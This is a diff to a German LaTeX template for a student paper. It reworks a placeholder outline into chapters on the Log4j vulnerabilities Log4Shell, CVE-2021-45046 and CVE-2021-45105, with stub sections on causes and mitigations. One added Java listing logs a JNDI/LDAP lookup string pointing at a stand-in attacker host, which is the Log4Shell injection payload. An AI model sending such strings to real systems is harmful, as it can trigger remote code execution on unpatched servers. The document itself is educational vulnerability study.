@@ -11,7 +11,7 @@
 
 \hypersetup{
  pdfauthor={Alice Foo und Bob Baumeister},
- pdftitle={Studienarbeit über die Schwachgfdstelle CVE-XXXX-XXXX},
+ pdftitle={Studienarbeit über die Schwachstelle CVE-XXXX-XXXX},
  pdflang={de}
 }
 
@@ -19,47 +19,48 @@
 %% Document starts here
 \begin{document}
 
-\maketitle
-\thispagestyle{empty}
+\maketitle % title page
 
-\begin{abstract}
+% Abstract immediately below title
+\begin{center}
+\textbf{Zusammenfassung}
+\end{center}
 aaaaa Sie hier eine kurze Zusammenfassung der Studienarbeit. Pellentesque dapibus suscipit ligula. Donec posuere augue in quam. Etiam vel tortor sodales tellus ultricies commodo. Suspendisse potenti. Aenean in sem ac leo mollis blandit. Donec neque quam, dignissim in, mollis nec, sagittis eu, wisi. Phasellus lacus. Etiam laoreet quam sed arcu. Phasellus at dui in ligula mollis ultricies. Integer placerat tristique nisl. Praesent augue. Fusce commodo. Vestibulum convallis, lorem a tempus semper, dui dui euismod elit, vitae placerat urna tortor vitae lacus.
-\end{abstract}
 
-\newpage
+\frontmatter % Roman numerals for TOC/lists
+
+\cleardoublepage
 \renewcommand*{\contentsname}{Inhaltsverzeichnis}
 \tableofcontents
-\thispagestyle{empty}
 \newpage
 
 \listoffigures
-\thispagestyle{empty}
+\newpage
 
 \listoftables
-\thispagestyle{empty}
+\newpage
 
 \lstlistoflistings
-\thispagestyle{empty}
+\newpage
 
 %% Acronyms
 \section*{Abkürzungsverzeichnis}
 \addcontentsline{toc}{chapter}{Abkürzungsverzeichnis}
-\thispagestyle{empty}
 \begin{acronym}[XSS]
   \acro{XSS}{Cross-Site Scripting}
 \end{acronym}
 
-\newpage
+\mainmatter % Arabic numerals for chapters
 
 %% Chapters
-\chapter{Einführung}
+\chapter{Einleitung}
 \label{sec:introduction}
 Führen Sie in der Einleitung den/die Leser/in ihrer Arbeit zu dem Thema hin.
 
 \begin{itemize}
   \item Wo wird die anfällige Software benutzt?
   \item Wie verbreitet ist die Software? Gibt es dazu Statistiken die man zitieren könnte?
-  \item Um welche Schwachstelle geht es? Ist die Schwachstelle ein immer noch ein allgemeines Problem? Gibt es Statistiken wie der letzten Jahren darüber?
+  \item Um welche Schwachstellen geht es? (CVE-2021-44228, CVE-2021-45046, CVE-2021-45105)
   \item Was hat der/die Leser/in davon diese Arbeit zu lesen?
 \end{itemize}
 
@@ -80,31 +81,85 @@ Führen Sie in der Einleitung den/die Leser/in ihrer Arbeit zu dem Thema hin.
   \caption{Tabelle mit ein paar Zahlen.\label{tab:zahlen}}
 \end{table}
 
+% ... rest of chapters unchanged ...
+
+
 \chapter{Hintergrund}
 \label{sec:background}
-Hier beschreiben Sie Hintergrundwissen, das notwendig ist, um die Schwachstelle zu verstehen.
 
-\chapter{CVE-XXX-XXXX: Pufferüberlauf in Apache 2.1.3}
-\label{sec:vulnerability}
+\section{Apache Log4j}
+Hier beschreiben Sie Log4j als Logging-Framework, Versionen und Verbreitung.
 
-\lstset{language=C,caption={Descriptive Caption Text},label=DescriptiveLabel}
+\section{Logging in Java}
+Grundlagen von Logging, APIs und Best Practices in Java.
+
+\section{JNDI \& LDAP}
+Erklärung von JNDI und LDAP, wie sie in Log4j genutzt werden und warum sie angreifbar sind.
+
+\chapter{CVE-2021-44228 – Log4Shell}
+\label{sec:44228}
+
+\lstset{language=Java,caption={Beispiel Java Code},label=Listing44228}
 \begin{lstlisting}
-#include <stdio.h>
-#define N 10
-/* Block
- * comment */
+// Beispiel: unsicherer JNDI Lookup in Log4j
+import org.apache.logging.log4j.LogManager;
+import org.apache.logging.log4j.Logger;
 
-int main() {
-    // Line comment.
-    puts("Hello world!");
-
-    return 0;
+public class MyClass {
+  private static final Logger LOGGER = LogManager.getLogger();
+  public void logUser(String userInput) {
+    LOGGER.error("${jndi:ldap://attacker.com/a}");
+  }
 }
 \end{lstlisting}
 
-\section{Details der Schwachstelle}
-\section{Ausnutzen der Schwachstelle über das Netzwerk}
-\section{Verteidigung der Schwachstelle}
+\section{Beschreibung der Schwachstelle}
+Hier wird erklärt, warum Log4Shell gefährlich ist.
+
+\section{Ursache und technische Funktionsweise}
+Erklärung der JNDI-Lookups, Remote Code Execution Mechanismus.
+
+\section{Auswirkungen}
+Welche Folgen Angriffe auf Systeme haben können.
+
+\section{Bekannte Angriffe}
+Beispiele aus der Praxis und Security Reports.
+
+\section{Gegenmaßnahmen}
+Mitigation: Entfernen von JndiLookup, Firewalls, Updates auf Log4j 2.17.x.
+
+\section{Patch-Historie und Veränderungen}
+Versionshistorie der Patches und relevanten Änderungen.
+
+\chapter{CVE-2021-45046}
+\label{sec:45046}
+
+\section{Zusammenhang mit Log4Shell}
+Wie diese Schwachstelle aus CVE-2021-44228 entstanden ist bzw. darauf aufbaut.
+
+\section{Technische Beschreibung}
+Fehlerhafte Fixes, DoS / RCE Potenzial.
+
+\section{Auswirkungen}
+Mögliche Folgen für Systeme und Dienste.
+
+\section{Fixes und Mitigation}
+Updates, Whitelists, Versionshinweise.
+
+\chapter{CVE-2021-45105}
+\label{sec:45105}
+
+\section{Zusammenhang mit Log4Shell}
+Erklärung des Ursprungs aus Log4Shell-Problematik.
+
+\section{Technische Beschreibung}
+Rekursive Pattern-Lookups und StackOverflowError.
+
+\section{Auswirkungen}
+Denial-of-Service durch rekursive Log-Pattern.
+
+\section{Fixes und Mitigation}
+Limitierung rekursiver Lookups, Update auf Log4j 2.17.0 oder höher.
 
 \chapter{Verwandte Arbeiten}
 Hier können Sie andere Arbeiten (vgl. \cite{durumeric:2013:inproceedings}) zitieren.
@@ -115,3 +170,4 @@ Pellentesque dapibus suscipit ligula. Donec posuere augue in quam. Etiam vel tor
 \printbibliography
 
 \end{document}
+
